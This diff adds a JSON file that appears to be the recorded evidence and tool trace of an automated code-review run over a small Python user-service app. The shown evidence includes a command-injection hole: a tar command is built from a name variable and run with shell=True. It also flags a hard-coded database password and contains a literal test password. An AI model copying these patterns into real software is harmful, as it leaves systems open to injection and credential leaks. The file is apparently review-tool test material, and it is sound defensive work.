+     },
+     {
+      "chunk_id": 10,
+      "path": "app/api/auth.py",
+      "language": "python",
+      "chunk_type": "tool:grep",
+      "start_line": 8,
+      "end_line": 14,
+      "header": "grep 'require_admin|require_user' in app/api/auth.py",
+      "content": "8: def require_user(authorization: str = Header(default=\"\")) -> str:\n14: def require_admin(x_admin_token: str = Header(default=\"\")) -> None:",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 11,
+      "path": "app/config.py",
+      "language": "python",
+      "chunk_type": "tool:grep",
+      "start_line": 6,
+      "end_line": 6,
+      "header": "grep 'SECRET_KEY' in app/config.py",
+      "content": "6: SECRET_KEY = os.environ.get(\"SECRET_KEY\", \"\")",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 12,
+      "path": "app/api/routes.py",
+      "language": "python",
+      "chunk_type": "tool:grep",
+      "start_line": 2,
+      "end_line": 52,
+      "header": "grep 'subprocess' in app/api/routes.py",
+      "content": "2: import subprocess\n16: rev = subprocess.run([\"git\", \"rev-parse\", \"--short\", \"HEAD\"], capture_output=True, text=True)\n52: subprocess.run(f\"tar czf {config.REPORTS_DIR}/{name}.tgz data/\", shell=True, check=True)",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 13,
+      "path": "app/config.py",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 11,
+      "end_line": 11,
+      "header": "CANDIDATE Hard-coded secret in `DB_PASSWORD`",
+      "content": "CANDIDATE (hardcoded-secret, high): Hard-coded secret in `DB_PASSWORD`\napp/config.py:11: DB_PASSWORD = \"Qm7\u2026(16 chars)\"",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 14,
+      "path": "app/domain/user.py",
+      "language": "python",
+      "chunk_type": "tool:read_file",
+      "start_line": 1,
+      "end_line": 23,
+      "header": "app/domain/user.py:1-23",
+      "content": " 1 | from dataclasses import dataclass\n 2 | \n 3 | from app.db.connection import get_connection\n 4 | \n 5 | \n 6 | @dataclass\n 7 | class User:\n 8 |     id: int\n 9 |     name: str\n10 |     email: str\n11 |     is_admin: bool = False\n12 |     disabled: bool = False\n13 | \n14 |     def to_dict(self) -> dict:\n15 |         return {\"id\": self.id, \"name\": self.name, \"email\": self.email, \"disabled\": self.disabled}\n16 | \n17 |     def save(self) -> None:\n18 |         with get_connection() as conn:\n19 |             conn.execute(\n20 |                 \"UPDATE users SET name = ?, email = ?, disabled = ? WHERE id = ?\",\n21 |                 (self.name, self.email, self.disabled, self.id),\n22 |             )",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 15,
+      "path": "app/domain/user.py",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 3,
+      "end_line": 3,
+      "header": "CANDIDATE domain code imports infrastructure code",
+      "content": "CANDIDATE (layer-violation, medium): domain code imports infrastructure code\n`app/domain/user.py` (domain) imports `app/db/connection.py` (infrastructure). The allowed direction is presentation \u2192 application \u2192 infrastructure \u2192 domain.",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 16,
+      "path": "app/services/users.py",
+      "language": "python",
+      "chunk_type": "tool:read_file",
+      "start_line": 1,
+      "end_line": 31,
+      "header": "app/services/users.py:1-31",
+      "content": " 1 | from app.domain.user import User\n 2 | \n 3 | \n 4 | def normalise_email(email: str) -> str:\n 5 |     return email.strip().lower()\n 6 | \n 7 | \n 8 | class UserService:\n 9 |     def __init__(self) -> None:\n10 |         from app.repositories.users import UserRepository\n11 | \n12 |         self.repo = UserRepository()\n13 | \n14 |     def get(self, user_id: int) -> User | None:\n15 |         return self.repo.get(user_id)\n16 | \n17 |     def search(self, name: str) -> list[User]:\n18 |         return self.repo.find_by_name(name)\n19 | \n20 |     def register(self, name: str, email: str) -> User:\n21 |         return self.repo.add(name, email)\n22 | \n23 |     def disable(self, user_id: int) -> None:\n24 |         user = self.repo.get(user_id)\n25 |         if user:\n26 |             user.disabled = True\n27 |             user.save()\n28 | \n29 |     def delete(self, user_id: int) -> None:\n30 |         self.repo.delete(user_id)",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 17,
+      "path": "app/repositories",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 0,
+      "end_line": 0,
+      "header": "CANDIDATE Dependency cycle between 2 modules",
+      "content": "CANDIDATE (module-cycle, medium): Dependency cycle between 2 modules\nModules in the cycle: app/repositories, app/services\nExample path: app/repositories \u2192 app/services \u2192 app/repositories",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 18,
+      "path": "app/repositories/users.py",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 0,
+      "end_line": 0,
+      "header": "CANDIDATE Import cycle between 2 files",
+      "content": "CANDIDATE (file-cycle, medium): Import cycle between 2 files\nImport cycle: app/repositories/users.py \u2192 app/services/users.py \u2192 app/repositories/users.py",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 19,
+      "path": "app/repositories/users.py",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 3,
+      "end_line": 3,
+      "header": "CANDIDATE infrastructure code imports application code",
+      "content": "CANDIDATE (layer-violation, medium): infrastructure code imports application code\n`app/repositories/users.py` (infrastructure) imports `app/services/users.py` (application). The allowed direction is presentation \u2192 application \u2192 infrastructure \u2192 domain.",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 20,
+      "path": "(candidate)",
+      "language": null,
+      "chunk_type": "tool:candidate",
+      "start_line": 0,
+      "end_line": 0,
+      "header": "CANDIDATE Test coverage proxy",
+      "content": "CANDIDATE (tests, low): Test coverage proxy\n1 test files for 7 code files.",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 21,
+      "path": ".",
+      "language": null,
+      "chunk_type": "tool:list_directory",
+      "start_line": 0,
+      "end_line": 0,
+      "header": "tree of .",
+      "content": "README.md\napp/  (7 files)\n  api/  (2 files)\n    auth.py\n    routes.py\n  config.py\n  db/  (1 files)\n    connection.py\n  domain/  (1 files)\n    user.py\n  repositories/  (1 files)\n    users.py\n  services/  (1 files)\n    users.py\npyproject.toml\ntests/  (1 files)\n  test_users.py",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     },
+     {
+      "chunk_id": 22,
+      "path": "tests/test_users.py",
+      "language": "python",
+      "chunk_type": "tool:read_file",
+      "start_line": 1,
+      "end_line": 12,
+      "header": "tests/test_users.py:1-12",
+      "content": " 1 | from app.services.users import normalise_email\n 2 | \n 3 | TEST_PASSWORD = \"Tr0ub4dor-x9Kq2Lm\"\n 4 | \n 5 | \n 6 | def test_normalise_email():\n 7 |     assert normalise_email(\"  Ann@Example.COM \") == \"ann@example.com\"\n 8 | \n 9 | \n10 | def test_password_fixture_is_long():\n11 |     assert len(TEST_PASSWORD) > 12",
+      "symbol": null,
+      "score": 0.0,
+      "signals": {}
+     }
+    ],
+    "trace": [
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "list_directory",
+      "args": {
+       "path": "app",
+       "depth": 3
+      },
+      "ok": true,
+      "evidence": [
+       5
+      ],
+      "elapsed_ms": 1.5
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/repositories/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       6
+      ],
+      "elapsed_ms": 1.3
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/services/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       7
+      ],
+      "elapsed_ms": 0.9
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/domain/user.py"
+      },
+      "ok": true,
+      "evidence": [
+       8
+      ],
+      "elapsed_ms": 0.7
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/routes.py"
+      },
+      "ok": true,
+      "evidence": [
+       9
+      ],
+      "elapsed_ms": 1.3
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/db/connection.py"
+      },
+      "ok": true,
+      "evidence": [
+       10
+      ],
+      "elapsed_ms": 0.9
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/auth.py"
+      },
+      "ok": true,
+      "evidence": [
+       11
+      ],
+      "elapsed_ms": 2.2
+     },
+     {
+      "kind": "tool",
+      "role": "architecture",
+      "name": "read_file",
+      "args": {
+       "path": "app/config.py"
+      },
+      "ok": true,
+      "evidence": [
+       12
+      ],
+      "elapsed_ms": 1.2
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/routes.py"
+      },
+      "ok": true,
+      "evidence": [
+       6
+      ],
+      "elapsed_ms": 2.1
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/config.py"
+      },
+      "ok": true,
+      "evidence": [
+       7
+      ],
+      "elapsed_ms": 1.4
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/repositories/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       8
+      ],
+      "elapsed_ms": 5.8
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/auth.py"
+      },
+      "ok": true,
+      "evidence": [
+       9
+      ],
+      "elapsed_ms": 2.1
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/services/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       10
+      ],
+      "elapsed_ms": 1.9
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/domain/user.py"
+      },
+      "ok": true,
+      "evidence": [
+       11
+      ],
+      "elapsed_ms": 1.6
+     },
+     {
+      "kind": "tool",
+      "role": "security",
+      "name": "read_file",
+      "args": {
+       "path": "app/db/connection.py"
+      },
+      "ok": true,
+      "evidence": [
+       12
+      ],
+      "elapsed_ms": 2.1
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "list_directory",
+      "args": {
+       "path": "",
+       "depth": 3
+      },
+      "ok": true,
+      "evidence": [
+       2
+      ],
+      "elapsed_ms": 2.7
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "README.md"
+      },
+      "ok": true,
+      "evidence": [
+       3
+      ],
+      "elapsed_ms": 1.2
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/routes.py"
+      },
+      "ok": true,
+      "evidence": [
+       4
+      ],
+      "elapsed_ms": 1.7
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/api/auth.py"
+      },
+      "ok": true,
+      "evidence": [
+       5
+      ],
+      "elapsed_ms": 1.6
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/config.py"
+      },
+      "ok": true,
+      "evidence": [
+       6
+      ],
+      "elapsed_ms": 1.4
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/db/connection.py"
+      },
+      "ok": true,
+      "evidence": [
+       7
+      ],
+      "elapsed_ms": 1.2
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/domain/user.py"
+      },
+      "ok": true,
+      "evidence": [
+       8
+      ],
+      "elapsed_ms": 0.8
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/repositories/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       9
+      ],
+      "elapsed_ms": 2.0
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "app/services/users.py"
+      },
+      "ok": true,
+      "evidence": [
+       10
+      ],
+      "elapsed_ms": 1.2
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "tests/test_users.py"
+      },
+      "ok": true,
+      "evidence": [
+       11
+      ],
+      "elapsed_ms": 1.1
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "read_file",
+      "args": {
+       "path": "pyproject.toml"
+      },
+      "ok": true,
+      "evidence": [
+       12
+      ],
+      "elapsed_ms": 0.9
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "follow_dependencies",
+      "args": {
+       "node": "app/api/routes.py",
+       "direction": "out",
+       "depth": 2
+      },
+      "ok": true,
+      "evidence": [
+       13
+      ],
+      "elapsed_ms": 4.5
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "grep",
+      "args": {
+       "pattern": "pickle"
+      },
+      "ok": true,
+      "evidence": [
+       14
+      ],
+      "elapsed_ms": 1.3
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "grep",
+      "args": {
+       "pattern": "subprocess"
+      },
+      "ok": true,
+      "evidence": [
+       15
+      ],
+      "elapsed_ms": 1.0
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "grep",
+      "args": {
+       "pattern": "require_admin|require_user"
+      },
+      "ok": true,
+      "evidence": [],
+      "elapsed_ms": 1.6
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "grep",
+      "args": {
+       "pattern": "SECRET_KEY"
+      },
+      "ok": true,
+      "evidence": [
+       16
+      ],
+      "elapsed_ms": 1.5
+     },
+     {
+      "kind": "tool",
+      "role": "feasibility",
+      "name": "grep",
+      "args": {
+       "pattern": "require_admin|require_user",
+       "is_regex": true
+      },
+      "ok": true,
+      "evidence": [
+       17,
+       18
+      ],
+      "elapsed_ms": 1.7
+     }
+    ],
+    "warnings": []
+   }
+  }
+ ]
+}
